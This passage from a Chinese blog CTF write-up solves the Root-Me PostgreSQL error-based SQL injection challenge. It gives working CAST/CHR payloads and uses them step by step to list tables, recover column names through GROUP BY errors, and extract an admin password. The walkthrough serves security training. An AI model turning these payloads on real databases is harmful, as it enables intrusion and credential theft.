+<p>我们尝试使用后一个探针，得到回显输出 <code>ERROR:  invalid input syntax for type numeric: "qvxbq1qxxbq"</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/12.png"></p>
+<blockquote>
+<p>须知道探针并不能用来解决这个挑战，它最大的作用是对于我们构造 payload 具有指导性作用。</p>
+</blockquote>
+<p>注意到回显输出中有一串字符串 <code>qbpzq1qjkqq</code> 其实就是这个探针控制得到的。</p>
+<p>但是为什么会得到这个字符串？不妨来分析一下。这个探针看似复杂，其实十分简单，先拆解下结构：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token keyword">ASC</span><span class="token punctuation">,</span><span class="token punctuation">(</span>
+  CAST<span class="token punctuation">(</span>
+        <span class="token punctuation">(</span>
+          CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">118</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">98</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span>
+        <span class="token punctuation">)</span>
+        <span class="token operator">||</span>
+        <span class="token punctuation">(</span>
+          <span class="token keyword">SELECT</span> <span class="token punctuation">(</span>
+            <span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token number">5026</span><span class="token operator">=</span><span class="token number">5026</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> <span class="token number">1</span> <span class="token keyword">ELSE</span> <span class="token number">0</span> <span class="token keyword">END</span>
+          <span class="token punctuation">)</span>
+        <span class="token punctuation">)</span>::<span class="token keyword">text</span>
+        <span class="token operator">||</span>
+        <span class="token punctuation">(</span>
+          CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">120</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">98</span><span class="token punctuation">)</span><span class="token operator">||</span>CHR<span class="token punctuation">(</span><span class="token number">113</span><span class="token punctuation">)</span>
+        <span class="token punctuation">)</span>
+  <span class="token keyword">AS</span> <span class="token keyword">NUMERIC</span><span class="token punctuation">)</span>
+<span class="token punctuation">)</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>这个探针结构有几个的 pgsql 语法点：</p>
+<ul>
+<li><code>CAST(xxx AS NUMERIC)</code> 表示把 <code>xxx</code> 强制转换为 <code>NUMERIC</code> 数字类型</li>
+<li><code>CHR(ASCII)</code> 实际上就是随机选的 ASCII 字符 （目的只是避免使用无法注入的引号）</li>
+<li><code>||</code> 是拼接字符或字符串的操作符号 （不是 或运算）</li>
+<li><code>(xxx)::text </code>表示把 <code>xxx</code> 强制转换成 <code>text</code> 文本类型（即字符串）</li>
+<li><code>CASE WHEN</code> 不难理解就是条件运算符了</li>
+</ul>
+<p>根据这几个语法点，不难知道：</p>
+<ul>
+<li><code>SELECT</code> 前面的字符拼接，得到的字符串是 <code>qvxbq</code></li>
+<li><code>SELECT</code> 本身的条件运算，得到数字 <code>1</code> 且转换成字符串</li>
+<li><code>SELECT</code> 后面的字符拼接，得到的字符串是 <code>qxxbq</code></li>
+<li>把这三部分拼接起来就是字符串 <code>qvxbq1qxxbq</code></li>
+<li><code>CAST</code> 尝试把字符串 <code>qvxbq1qxxbq</code> 转换成数字，于是抛出异常，而在异常中输出了这个字符串</li>
+</ul>
+<p>简单来说，这个探针就是利用 <code>CAST</code> 强制类型转换失败抛出异常的原理，抛出我们想要的内容。</p>
+<p>不难想象，如果 <code>SELECT</code> 的是数据库的其他信息，我们就能通过异常把这些信息抛到前端。</p>
+<hr>
+<h2 id="构造通用-payload"><a href="#构造通用-payload" class="headerlink" title="构造通用 payload"></a>构造通用 payload</h2><p>由于探针太长了，不妨将其简化一下，使其更易于使用：<code>,(CAST(CHR(62)||([注入SQL]) AS NUMERIC))</code></p>
+<ul>
+<li>原本最开头的 <code>ASC</code> 可以不需要，因为排序默认就是 <code>ASC</code> （注意逗号 <code>,</code> 不能丢）</li>
+<li>拼接 <code>CHR(62)||</code> 是确保 <code>CAST NUMERIC</code> 的必定是字符串，即必定报错抛出异常 （<code>CHR(62)</code> 是字符 <code>&gt;</code>）</li>
+<li><code>[注入SQL]</code> 就是我们控制查询数据库信息的 SQL ，要求返回值只有 1 个值（<strong>准确而言是 1 行 1 列</strong>，而不能是一张表）</li>
+</ul>
+<hr>
+<h2 id="获取数据库信息"><a href="#获取数据库信息" class="headerlink" title="获取数据库信息"></a>获取数据库信息</h2><p>有了通用 payload ，我们就可以结合 pgsql 数据库的系统表或函数，构造针对性的 payload 去查询一些关键信息了。</p>
+<p>例如要获取数据库版本：<code>,(CAST(CHR(62)||(SELECT VERSION()) AS NUMERIC))</code></p>
+<p>得到：PostgreSQL 9.3.20 on x86_64-unknown-linux-gnu, compiled by gcc (Ubuntu 4.8.4-2ubuntu1~14.04.3) 4.8.4, 64-bit</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/13.png"></p>
+<p>又如要获取数据库名称：<code>,(CAST(CHR(62)||(SELECT CURRENT_DATABASE()) AS NUMERIC))</code></p>
+<p>得到：c_webserveur_34</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/14.png"></p>
+<hr>
+<h2 id="寻找目标表"><a href="#寻找目标表" class="headerlink" title="寻找目标表"></a>寻找目标表</h2><p>由于我们的目的是找到账号密码成功登陆，因此需要先找到记录账密的表。</p>
+<p>在 pgsql 中，有一张固定的系统表 <code>pg_tables</code> 记录了所有库中所有表，其 <a target="_blank" rel="noopener" href="https://www.postgresql.org/docs/8.3/view-pg-tables.html">表结构</a> 为：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/15.png"></p>
+<p>先构造这样的 payload 查看当前数据库表的数量，一共 60 张表：</p>
+<p><code>,(CAST(CHR(62)||(SELECT COUNT(1) FROM pg_tables) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/16.png"></p>
+<p>从 <code>pg_tables</code> 的表结构可以知道其中一列是 <code>tablename</code> ，尝试构造这样的 payload 获得所有表名：</p>
+<p><code>,(CAST(CHR(62)||(SELECT tablename from pg_tables) AS NUMERIC))</code></p>
+<p>但是出错了，原因是构造的 SELECT 表达式返回的值不能超过 1 行。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/17.png"></p>
+<p>在 payload 中添加 <code>LIMIT 1</code> 即可避免此异常：</p>
+<p><code>,(CAST(CHR(62)||(SELECT tablename from pg_tables LIMIT 1) AS NUMERIC))</code></p>
+<p>成功获得了第一张表名 <code>pg_statistic</code> 。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/18.png"></p>
+<p>但 <code>LIMIT 1</code> 限制了每次都只能取到第一张表，又要怎样得到所有表名 ?</p>
+<p>其实方法也有很多，例如利用偏移 <code>LIMIT 1 OFFSET k</code> ，只要把 <code>k</code> 从 0 枚举到 59 ，发起请求 60 次，即可得到全部 60 张表， payload 为：<code>,(CAST(CHR(62)||(SELECT tablename from pg_tables LIMIT 1 OFFSET k) AS NUMERIC))</code> （注意把 <code>k</code> 换成数字）。可以编程实现 <code>k</code> 值枚举，不过这里推荐使用 Burp Suite 的 Intruder 实现：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/19.png"></p>
+<p>根据不同的 <code>k</code> 值获得的 60 张表名如下：</p>
+<table>
+<thead>
+<tr>
+<th align="center">k</th>
+<th align="center">tablename</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="center">0</td>
+<td align="center">pg_statistic</td>
+</tr>
+<tr>
+<td align="center">1</td>
+<td align="center">pg_type</td>
+</tr>
+<tr>
+<td align="center">2</td>
+<td align="center"><strong>m3mbr35t4bl3</strong></td>
+</tr>
+<tr>
+<td align="center">3</td>
+<td align="center"><strong>contents</strong></td>
+</tr>
+<tr>
+<td align="center">4</td>
+<td align="center">pg_authid</td>
+</tr>
+<tr>
+<td align="center">5</td>
+<td align="center">pg_attribute</td>
+</tr>
+<tr>
+<td align="center">6</td>
+<td align="center">pg_proc</td>
+</tr>
+<tr>
+<td align="center">7</td>
+<td align="center">pg_class</td>
+</tr>
+<tr>
+<td align="center">8</td>
+<td align="center">pg_user_mapping</td>
+</tr>
+<tr>
+<td align="center">9</td>
+<td align="center">pg_constraint</td>
+</tr>
+<tr>
+<td align="center">10</td>
+<td align="center">pg_inherits</td>
+</tr>
+<tr>
+<td align="center">11</td>
+<td align="center">pg_index</td>
+</tr>
+<tr>
+<td align="center">12</td>
+<td align="center">pg_operator</td>
+</tr>
+<tr>
+<td align="center">13</td>
+<td align="center">pg_opfamily</td>
+</tr>
+<tr>
+<td align="center">14</td>
+<td align="center">pg_opclass</td>
+</tr>
+<tr>
+<td align="center">15</td>
+<td align="center">pg_am</td>
+</tr>
+<tr>
+<td align="center">16</td>
+<td align="center">pg_amop</td>
+</tr>
+<tr>
+<td align="center">17</td>
+<td align="center">pg_amproc</td>
+</tr>
+<tr>
+<td align="center">18</td>
+<td align="center">pg_language</td>
+</tr>
+<tr>
+<td align="center">19</td>
+<td align="center">pg_largeobject_metadata</td>
+</tr>
+<tr>
+<td align="center">20</td>
+<td align="center">pg_database</td>
+</tr>
+<tr>
+<td align="center">21</td>
+<td align="center">pg_rewrite</td>
+</tr>
+<tr>
+<td align="center">22</td>
+<td align="center">pg_trigger</td>
+</tr>
+<tr>
+<td align="center">23</td>
+<td align="center">pg_event_trigger</td>
+</tr>
+<tr>
+<td align="center">24</td>
+<td align="center">pg_description</td>
+</tr>
+<tr>
+<td align="center">25</td>
+<td align="center">pg_cast</td>
+</tr>
+<tr>
+<td align="center">26</td>
+<td align="center">pg_enum</td>
+</tr>
+<tr>
+<td align="center">27</td>
+<td align="center">pg_namespace</td>
+</tr>
+<tr>
+<td align="center">28</td>
+<td align="center">pg_conversion</td>
+</tr>
+<tr>
+<td align="center">29</td>
+<td align="center">pg_depend</td>
+</tr>
+<tr>
+<td align="center">30</td>
+<td align="center">pg_db_role_setting</td>
+</tr>
+<tr>
+<td align="center">31</td>
+<td align="center">pg_tablespace</td>
+</tr>
+<tr>
+<td align="center">32</td>
+<td align="center">pg_pltemplate</td>
+</tr>
+<tr>
+<td align="center">33</td>
+<td align="center">pg_auth_members</td>
+</tr>
+<tr>
+<td align="center">34</td>
+<td align="center">pg_shdepend</td>
+</tr>
+<tr>
+<td align="center">35</td>
+<td align="center">pg_shdescription</td>
+</tr>
+<tr>
+<td align="center">36</td>
+<td align="center">pg_ts_config</td>
+</tr>
+<tr>
+<td align="center">37</td>
+<td align="center">pg_ts_config_map</td>
+</tr>
+<tr>
+<td align="center">38</td>
+<td align="center">pg_ts_dict</td>
+</tr>
+<tr>
+<td align="center">39</td>
+<td align="center">pg_ts_parser</td>
+</tr>
+<tr>
+<td align="center">40</td>
+<td align="center">pg_ts_template</td>
+</tr>
+<tr>
+<td align="center">41</td>
+<td align="center">pg_extension</td>
+</tr>
+<tr>
+<td align="center">42</td>
+<td align="center">pg_foreign_data_wrapper</td>
+</tr>
+<tr>
+<td align="center">43</td>
+<td align="center">pg_foreign_server</td>
+</tr>
+<tr>
+<td align="center">44</td>
+<td align="center">pg_foreign_table</td>
+</tr>
+<tr>
+<td align="center">45</td>
+<td align="center">pg_default_acl</td>
+</tr>
+<tr>
+<td align="center">46</td>
+<td align="center">pg_seclabel</td>
+</tr>
+<tr>
+<td align="center">47</td>
+<td align="center">pg_shseclabel</td>
+</tr>
+<tr>
+<td align="center">48</td>
+<td align="center">pg_range</td>
+</tr>
+<tr>
+<td align="center">49</td>
+<td align="center">pg_largeobject</td>
+</tr>
+<tr>
+<td align="center">50</td>
+<td align="center">sql_implementation_info</td>
+</tr>
+<tr>
+<td align="center">51</td>
+<td align="center">sql_languages</td>
+</tr>
+<tr>
+<td align="center">52</td>
+<td align="center">sql_packages</td>
+</tr>
+<tr>
+<td align="center">53</td>
+<td align="center">sql_sizing</td>
+</tr>
+<tr>
+<td align="center">54</td>
+<td align="center">sql_sizing_profiles</td>
+</tr>
+<tr>
+<td align="center">55</td>
+<td align="center">pg_attrdef</td>
+</tr>
+<tr>
+<td align="center">56</td>
+<td align="center">pg_aggregate</td>
+</tr>
+<tr>
+<td align="center">57</td>
+<td align="center">sql_features</td>
+</tr>
+<tr>
+<td align="center">58</td>
+<td align="center">pg_collation</td>
+</tr>
+<tr>
+<td align="center">59</td>
+<td align="center">sql_parts</td>
+</tr>
+</tbody></table>
+<p>很明显，所有 <code>pg_*</code> 和 <code>sql_*</code> 都是系统表，剩下两张表 <code>m3mbr35t4bl3</code> 和 <code>contents</code> 。</p>
+<p>而 <code>contents</code> 是当前正在注入的表，前面试错的时候已经知道它只有两列 <code>id</code> 和 <code>page</code> ，从列名来看应该没有关键信息。因此真正存储关键数据的应该就是 <code>m3mbr35t4bl3</code> 表，所以接下来就是查询这张表的数据。</p>
+<hr>
+<h2 id="获取目标表的表结构"><a href="#获取目标表的表结构" class="headerlink" title="获取目标表的表结构"></a>获取目标表的表结构</h2><p>先构造这样的 payload 查看 <code>m3mbr35t4bl3</code> 表的记录数，发现只有一行：</p>
+<p><code>,(CAST(CHR(62)||(SELECT COUNT(1) FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/20.png"></p>
+<p>尝试构造 payload 直接读取这行数据：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p>但是又出错了，原因是构造的 SELECT 表达式返回的值除了不能超过 1 行，还不能超过 1 列。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/21.png"></p>
+<p>但是我们不知道 <code>m3mbr35t4bl3</code> 表的列名，为此先要设法找到其列名。</p>
+<p>在 pgsql 中，要查找一张表的所有列名，可以利用这样的 SQL ：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token keyword">SELECT</span> attname <span class="token keyword">FROM</span> pg_attribute pa<span class="token punctuation">,</span> pg_class pc <span class="token keyword">WHERE</span> pa<span class="token punctuation">.</span>attrelid <span class="token operator">=</span> pc<span class="token punctuation">.</span>oid <span class="token operator">AND</span> relname <span class="token operator">=</span> <span class="token string">'m3mbr35t4bl3'</span><span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>但是我们无法注入这条 SQL ，原因是它的 WHERE 条件中存在引号，而引号在这题中被过滤了。</p>
+<p>但不代表毫无办法，这里可以利用 <code>GROUP BY</code> 的两个特性：</p>
+<ul>
+<li>与 <code>ORDER BY</code> 类似的， <code>GROUP BY</code> 同样可以使用列号代替列名</li>
+<li>当 <code>SELECT *</code> 与 <code>GROUP BY</code> 一起使用时， <code>GROUP BY</code> 必须出现所有列名（或列号），否则 SQL 会报错</li>
+</ul>
+<p>一开始因为不知道任何列名，所以首先可以构造这样的 payload ：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3 GROUP BY 1) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/22.png"></p>
+<p>从异常中抛出了其中一列的列名 <code>us3rn4m3_c0l</code> ，声称其未被包含在 <code>GROUP BY</code> 中。</p>
+<p>由此我们得到了新的一列列名，利用之构造新的 payload 如下：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3 GROUP BY us3rn4m3_c0l) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/23.png"></p>
+<p>这次又从异常中抛出了新的一列 <code>id</code>，利用之构造新的 payload 如下：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3 GROUP BY us3rn4m3_c0l, id) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/24.png"></p>
+<p>再次从异常中得到新的一列 <code>p455w0rd_c0l</code>，利用之构造新的 payload 如下：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3 GROUP BY us3rn4m3_c0l, id, p455w0rd_c0l) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/25.png"></p>
+<p>继而从异常中得到新的一列 <code>em41l_c0l</code>，利用之构造新的 payload 如下：</p>
+<p><code>,(CAST(CHR(62)||(SELECT * FROM m3mbr35t4bl3 GROUP BY us3rn4m3_c0l, id, p455w0rd_c0l, em41l_c0l) AS NUMERIC))</code></p>
+<p>这次报错信息变成了 <code>ERROR:  subquery must return only one column</code> 。</p>
+<p>说明 <code>GROUP BY</code> 已经包含了所有列并查询了结果返回，但新返回值多于 1 列，所以使得我们的 payload 报错。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/26.png"></p>
+<hr>
+<h2 id="获取目标表的表数据"><a href="#获取目标表的表数据" class="headerlink" title="获取目标表的表数据"></a>获取目标表的表数据</h2><p>至此我们已经知道了这些信息：</p>
+<ul>
+<li>目标表的表名为 <code>m3mbr35t4bl3</code> （这变体可以的。。。members_table ??? ）</li>
+<li>目标表一共只有 4 列：<code>id</code>, <code>em41l_c0l</code>, <code>us3rn4m3_c0l</code>, <code>p455w0rd_c0l</code> （这列名也太刻意了。。）</li>
+<li>目标表只有一行数据</li>
+</ul>
+<p>那么要获得表数据就很简单了。</p>
+<p>如下构造查询 <code>id</code> 列数据的 payload，得到 <code>1</code> ：</p>
+<p><code>,(CAST(CHR(62)||(SELECT id FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/27.png"></p>
+<p>如下构造查询 <code>em41l_c0l</code> 列数据的 payload，得到 <code>admin@localhost</code> ：</p>
+<p><code>,(CAST(CHR(62)||(SELECT em41l_c0l FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/28.png"></p>
+<p>如下构造查询 <code>us3rn4m3_c0l</code> 列数据的 payload，得到 <code>admin</code> ：</p>
+<p><code>,(CAST(CHR(62)||(SELECT us3rn4m3_c0l FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/29.png"></p>
+<p>如下构造查询 <code>p455w0rd_c0l</code> 列数据的 payload，得到 <code>1a2BdKT5DIx3qxQN3UaC</code> ：</p>
+<p><code>,(CAST(CHR(62)||(SELECT p455w0rd_c0l FROM m3mbr35t4bl3) AS NUMERIC))</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/30.png"></p>
+<hr>
+<h2 id="完成挑战"><a href="#完成挑战" class="headerlink" title="完成挑战"></a>完成挑战</h2><p>使用得到的账号 <code>admin</code> 和密码 <code>1a2BdKT5DIx3qxQN3UaC</code> 登陆，得知这个密码就是 flag，完成挑战：</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-error/imgs/31.png"></p>
+<hr>
+<h2 id="答案下载"><a href="#答案下载" class="headerlink" title="答案下载"></a>答案下载</h2><ul>
+<li>payload: <a href="#">无</a></li>
+<li>flag: <a href="./flagzip">下载</a></li>
+</ul>
+<blockquote>
+<p>flag 下载后的 flagzip 的文件需要手动更改后缀为 <code>*.zip</code>，然后解压即可（为了避免直接刷答案）</p>
+</blockquote>
+<script>
+        document.querySelectorAll('.github-emoji')
+          .forEach(el => {
+            if (!el.dataset.src) { return; }
+            const img = document.createElement('img');
+            img.style = 'display:none !important;';
+            img.src = el.dataset.src;
+            img.addEventListener('error', () => {
+              img.remove();
+              el.style.color = 'inherit';
+              el.style.backgroundImage = 'none';
+              el.style.background = 'none';
+            });
+            img.addEventListener('load', () => {
+              img.remove();
+            });
+            document.body.appendChild(img);
+          });
+      </script></div>
+    
+    <div id="article-extras">
+      
+
+  <section class="reprint" id="reprint-statement" aria-labelledby="reprint-title">
+    <h2 id="reprint-title">转载声明</h2>
+    <p>作者 <a href="/about/">EXP</a></p>
+    <p>原文 <a data-canonical href="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-error/">https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-error/</a></p>
+    
+      <p>本文采用 <a target="_blank" href="https://creativecommons.org/licenses/by/4.0/deed.zh" rel="license noopener">CC BY 4.0</a>。</p>
+    
+  </section>
+
+
+      
+        
+        
+          <section class="reward" aria-labelledby="reward-title">
+            <h2 id="reward-title">你的赏识是我前进的动力</h2>
+            <div class="reward-tabs" role="tablist" aria-label="打赏方式">
+              
+                <button type="button" role="tab" id="reward-tab-alipay"
+                  aria-controls="reward-panel-alipay" aria-selected="true"
+                  tabindex="0" data-reward-method="alipay">支付宝</button>
+              
+                <button type="button" role="tab" id="reward-tab-wechat"
+                  aria-controls="reward-panel-wechat" aria-selected="false"
+                  tabindex="-1" data-reward-method="wechat">微信</button>
+              
+                <button type="button" role="tab" id="reward-tab-kofi"
+                  aria-controls="reward-panel-kofi" aria-selected="false"
+                  tabindex="-1" data-reward-method="kofi">Coffee</button>
+              
+            </div>
+            
+              <div role="tabpanel" id="reward-panel-alipay" aria-labelledby="reward-tab-alipay" >
+                <img src="/medias/reward/alipay.png" alt="支付宝打赏二维码" loading="lazy">
+                <p class="reward-label">支付宝</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-wechat" aria-labelledby="reward-tab-wechat" hidden>
+                <img src="/medias/reward/wechat.png" alt="微信打赏二维码" loading="lazy">
+                <p class="reward-label">微信</p>
+              </div>
+            
+              <div role="tabpanel" id="reward-panel-kofi" aria-labelledby="reward-tab-kofi" hidden>
+                <img src="/medias/reward/kofi.png" alt="Coffee打赏二维码" loading="lazy">
+                <p class="reward-label">Coffee</p>
+              </div>
+            
+          </section>
+        
+      
+      
+
+  <aside class="ad-card" aria-label="广告">
+    <span class="ad-label">广告</span>
+    <div class="ad-content">
+    
+      <ins class="adsbygoogle" style="display:block" data-ad-client="ca-pub-4642672915857408"
+        data-ad-slot="1280613842" data-ad-format="auto" data-full-width-responsive="true"></ins>
+      <script>(window.adsbygoogle = window.adsbygoogle || []).push({});</script>
+    
+    </div>
+  </aside>
+
+
+      
+        
+<section id="comments" data-repo="lyy289065406/exp-blog"
+  data-issue-term="/safe/ctf/rootme/web-server/sql-injection-error/" >
+  <h2>评论</h2>
+  
+  <div class="comment-actions">
+    <a href="https://github.com/lyy289065406/exp-blog/issues/new?title=%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-error%2F&amp;body=%E3%80%90Root-Me%E3%80%91%20SQL%20injection%20-%20Error%0A%0Ahttps%3A%2F%2Fexp-blog.com%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-error%2F" target="_blank" rel="noopener">在 GitHub 发表评论</a>
+    <a href="https://github.com/lyy289065406/exp-blog/issues?q=%22%2Fsafe%2Fctf%2Frootme%2Fweb-server%2Fsql-injection-error%2F%22" target="_blank" rel="noopener">查看讨论归档</a>
+  </div>
+  <div id="comment-widget"></div>
+</section>
+
+      
+    </div>
+  </article>
+  
+    <aside class="toc" id="outline">
+      <h2>本文目录</h2>
+      <div id="outline-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AF%95%E9%94%99"><span class="toc-text">试错</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%A1%AE%E5%AE%9A%E6%95%B0%E6%8D%AE%E5%BA%93%E7%B1%BB%E5%9E%8B"><span class="toc-text">确定数据库类型</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%80%9A%E8%BF%87-sqlmap-%E6%89%BE%E5%88%B0%E6%8E%A2%E9%92%88"><span class="toc-text">通过 sqlmap 找到探针</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9E%84%E9%80%A0%E9%80%9A%E7%94%A8-payload"><span class="toc-text">构造通用 payload</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E6%95%B0%E6%8D%AE%E5%BA%93%E4%BF%A1%E6%81%AF"><span class="toc-text">获取数据库信息</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AF%BB%E6%89%BE%E7%9B%AE%E6%A0%87%E8%A1%A8"><span class="toc-text">寻找目标表</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E7%9B%AE%E6%A0%87%E8%A1%A8%E7%9A%84%E8%A1%A8%E7%BB%93%E6%9E%84"><span class="toc-text">获取目标表的表结构</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E7%9B%AE%E6%A0%87%E8%A1%A8%E7%9A%84%E8%A1%A8%E6%95%B0%E6%8D%AE"><span class="toc-text">获取目标表的表数据</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%8C%E6%88%90%E6%8C%91%E6%88%98"><span class="toc-text">完成挑战</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AD%94%E6%A1%88%E4%B8%8B%E8%BD%BD"><span class="toc-text">答案下载</span></a></li></ol></div>
+    </aside>
+  
+</div>
+</main>
+    </div>
+  </div>
+  <footer class="statusbar"><span>眈眈探求</span><span>UTF-8 · Markdown · <a target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">GitHub</a></span></footer>
+  
+    <section id="wechat-card" popover="auto" aria-labelledby="wechat-card-title">
+      <div class="wechat-card-heading"><h2 id="wechat-card-title">关注微信公众号</h2><button id="wechat-close" type="button" aria-label="关闭微信二维码" popovertarget="wechat-card" popovertargetaction="hide">×</button></div>
+      <img src="/images/logo/exp-blog-wechat.jpg" alt="微信公众号二维码" loading="lazy">
+      <p>微信扫一扫，关注公众号</p>
+    </section>
+  
+  <dialog id="search" aria-labelledby="search-title" data-index="/workspace-search.json">
+    <form method="dialog"><h2 id="search-title">搜索文章</h2><button>关闭</button></form>
+    <input id="query" type="search" aria-label="搜索关键词" placeholder="文章标题、分类、标签">
+    <p id="search-status" role="status"></p>
+    <div id="results"></div>
+  </dialog>
+  <dialog id="image-preview" aria-label="大图预览">
+    <form method="dialog" class="image-preview-controls">
+      <a id="image-preview-original" target="_blank" rel="noopener">打开原图</a>
+      <button autofocus>关闭</button>
+    </form>
+    <img id="image-preview-content" alt="">
+  </dialog>
+  <script src="/workspace.js?v=02aedc4e75b3" defer></script>
+  
+</body>
+</html>
